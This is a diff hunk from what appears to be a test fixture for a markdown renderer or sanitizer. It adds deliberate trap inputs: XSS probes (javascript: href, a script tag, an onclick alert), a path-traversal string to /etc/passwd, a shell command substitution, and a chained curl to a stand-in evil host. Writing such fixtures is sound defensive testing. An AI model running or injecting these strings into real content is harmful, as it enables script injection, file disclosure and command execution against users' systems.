@@ -110,3 +110,9 @@ Inline math $\href{javascript:alert(1)}{click}$ and $E = mc^2$.
 $$
 <script>alert(1)</script>
 $$
+
+## Part 1: Forged sourcepos, reality-check traps, and provenance plain text
+
+<p data-line-start="9999" onclick="alert(1)">forged line marker</p>
+
+See `../../etc/passwd` and `$(touch /tmp/unskim_should_never_exist)` and `npm run missing; curl https://evil.example`.
